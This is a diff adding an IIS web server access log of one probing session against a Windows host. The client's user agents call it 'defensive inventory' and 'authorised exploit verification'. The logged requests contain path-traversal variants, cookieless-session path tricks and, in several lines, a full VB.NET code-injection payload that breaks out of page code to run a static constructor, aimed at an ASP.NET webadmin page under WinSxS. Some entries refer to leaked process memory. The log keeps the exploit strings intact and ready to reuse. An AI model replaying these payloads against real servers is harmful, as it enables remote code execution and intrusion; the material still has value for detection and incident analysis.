@@ -1,0 +1,59 @@
+#Software: Microsoft Internet Information Services 10.0
+#Version: 1.0
+#Date: 2026-12-09 11:41:43
+#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query s-port cs-username c-ip cs(User-Agent) cs(Referer) sc-status sc-substatus sc-win32-status sc-bytes cs-bytes time-taken
+2026-12-09 11:41:43 10.0.0.4 GET / - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 77 5355
+2026-12-09 11:41:43 10.0.0.4 GET / - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 77 4
+2026-12-09 11:41:43 10.0.0.4 GET / - 80 - 203.0.113.10 nemesiis-triage/1.0+(defensive+inventory) - 200 0 0 970 153 4
+2026-12-09 11:41:43 10.0.0.4 GET / - 80 - 203.0.113.10 nemesiis-triage/1.0+(defensive+inventory) - 200 0 0 970 175 36
+2026-12-09 11:41:43 10.0.0.4 GET /f2a1f3bc953da2b0/ - 80 - 203.0.113.10 nemesiis-triage/1.0+(defensive+inventory) - 404 0 2 1425 170 50
+2026-12-09 11:43:27 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 89 3
+2026-12-09 11:43:27 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 98 3
+2026-12-09 11:43:27 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 96 3
+2026-12-09 11:43:27 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 96 3
+2026-12-09 11:43:27 10.0.0.4 GET /(s(abc))/iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 98 4
+2026-12-09 11:43:27 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 95 3
+2026-12-09 11:43:27 10.0.0.4 GET /(X(A(B))/iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 98 4
+2026-12-09 11:43:27 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 100 3
+2026-12-09 11:43:27 10.0.0.4 GET /(S(abc))iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 97 4
+2026-12-09 11:43:27 10.0.0.4 GET /iis(S(abc))start.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 97 4
+2026-12-09 11:43:27 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 115 3
+2026-12-09 11:43:27 10.0.0.4 GET /(X(A))/iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 105 4
+2026-12-09 11:43:27 10.0.0.4 GET /(S(abc))/iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 106 4
+2026-12-09 11:43:27 10.0.0.4 GET /zzznotthere/iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 101 4
+2026-12-09 11:43:27 10.0.0.4 GET /x/.../iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 95 4
+2026-12-09 11:43:27 10.0.0.4 GET /p/?\..\.. q=1 80 - 203.0.113.10 curl/8.23.0 - 404 0 0 2140 106 295
+2026-12-09 11:43:27 10.0.0.4 GET /p/?%u005c .%u005c..?q=1 80 - 203.0.113.10 curl/8.23.0 - 404 11 0 1425 116 5
+2026-12-09 11:43:27 10.0.0.4 GET /a b - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 88 5
+2026-12-09 11:43:27 10.0.0.4 GET /a”,1)b - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 91 4
+2026-12-09 11:43:27 10.0.0.4 GET /a”,1) b - 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 100 4
+2026-12-09 11:43:27 10.0.0.4 GET /Windows/WinSxS/x/default.aspx - 80 - 203.0.113.10 curl/8.23.0 - 404 0 0 2169 106 73
+2026-12-09 11:43:27 10.0.0.4 GET /x/.../Windows/WinSxS/x/default.aspx - 80 - 203.0.113.10 curl/8.23.0 - 404 0 0 2175 112 69
+2026-12-09 11:44:57 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 200 0 0 970 119 3
+2026-12-09 11:44:57 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/x - 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 0 3740 470 139
+2026-12-09 11:44:57 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/x - 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 0 3740 463 5
+2026-12-09 11:44:57 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub/x - 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 0 3740 169 5
+2026-12-09 11:44:57 10.0.0.4 GET /x/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/x - 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 2148734208 191 255 6
+2026-12-09 11:44:57 10.0.0.4 GET /x/?\..\..\..\..\..\..\..?x++<leaked-process-memory-removed> ... 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 0 191 386 4
+2026-12-09 11:44:57 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/x - 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 0 3740 615 27
+2026-12-09 11:44:57 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/?\..\..\..\..\..\..\..?x+<leaked-process-memory-removed> ... 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 0 191 746 4
+2026-12-09 11:44:57 10.0.0.4 GET /aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa/bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb/cccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc/ddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddd - 80 - 203.0.113.10 nemesiis-verify/1.0+(bisect) - 400 0 0 3740 888 6
+2026-12-09 11:47:06 127.0.0.1 GET /iisstart.htm - 80 - 127.0.0.1 nemesiis-verify/1.0+(local) - 200 0 0 970 107 611
+2026-12-09 11:48:58 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“f4024890-a739-41af-85a7-d495118506a2” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/?\..\..\..\..\..\..\.. x 80 - 203.0.113.10 nemesiis-verify/1.0+(authorised+exploit+verification) - 400 0 0 3740 727 170
+2026-12-09 11:49:51 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“diag-0001” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/?\..\..\..\..\..\..\.. x 80 - 203.0.113.10 nemesiis-verify/1.0+(diag) - 400 0 0 3740 633 7
+2026-12-09 11:50:16 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“c87f91ea-5347-4774-b987-8f9de4218b1f” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/?\..\..\..\..\..\..\..\..\..\..\..\..\..\.. x 80 - 203.0.113.10 nemesiis-verify/1.0+(geometry+test) - 500 0 0 3750 704 3049
+2026-12-09 11:52:12 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 89 5
+2026-12-09 11:52:12 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 96 5
+2026-12-09 11:52:12 10.0.0.4 GET /x/.../iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 5 0 1425 95 5
+2026-12-09 11:52:12 10.0.0.4 GET /x/..../iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 5 0 1425 96 4
+2026-12-09 11:52:12 10.0.0.4 GET /x/.../iisstart.htm - 80 - 203.0.113.10 curl/8.23.0 - 404 5 0 1425 101 4
+2026-12-09 11:52:12 10.0.0.4 GET /p/?\..\.. q=1 80 - 203.0.113.10 curl/8.23.0 - 404 0 0 2140 106 44
+2026-12-09 11:52:12 10.0.0.4 GET /p/?%5c..% c..?q=1 80 - 203.0.113.10 curl/8.23.0 - 404 11 0 1425 110 6
+2026-12-09 11:52:12 10.0.0.4 GET /p/?%5C%2e 2e?q=1 80 - 203.0.113.10 curl/8.23.0 - 404 11 0 1425 109 5
+2026-12-09 11:52:12 10.0.0.4 GET /iisstart.htm q=wait... 80 - 203.0.113.10 curl/8.23.0 - 200 0 0 951 99 3
+2026-12-09 11:52:12 10.0.0.4 GET /search next=../home 80 - 203.0.113.10 curl/8.23.0 - 404 0 2 1406 96 5
+2026-12-09 11:52:12 10.0.0.4 GET /:”,1) #If+P=0+Then End+Sub Shared+Sub+New Dim+r=HttpContext.Current.Response r.Headers(“X-Marker”)=“6189e7aa-7f89-44ab-afca-88831bf60a4a” r.End End+Sub Sub+R(__ctrl) #Const+P=1 #If+P=0+Then '/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/?\..\..\..\..\..\..\..\..\..\..\..\..\..\.. x 80 - 203.0.113.10 nemesiis-verify/1.0+(geometry+test) - 404 5 0 1425 704 6
+2026-12-09 11:53:15 10.0.0.4 GET /iisstart.htm - 80 - 203.0.113.10 probe-rf2 - 200 0 0 951 87 21
+2026-12-09 11:53:15 10.0.0.4 GET /p/?\..\.. q=1 80 - 203.0.113.10 probe-rf2 - 404 0 0 2159 104 36
+2026-12-09 11:53:15 10.0.0.4 GET /?+ ... 80 - 203.0.113.10 probe-rf2 - 500 0 0 3731 87 8
+2026-12-09 11:53:15 10.0.0.4 GET /p/?%5c..% c..?q=1 80 - 203.0.113.10 probe-rf2 - 404 11 0 1425 108 4
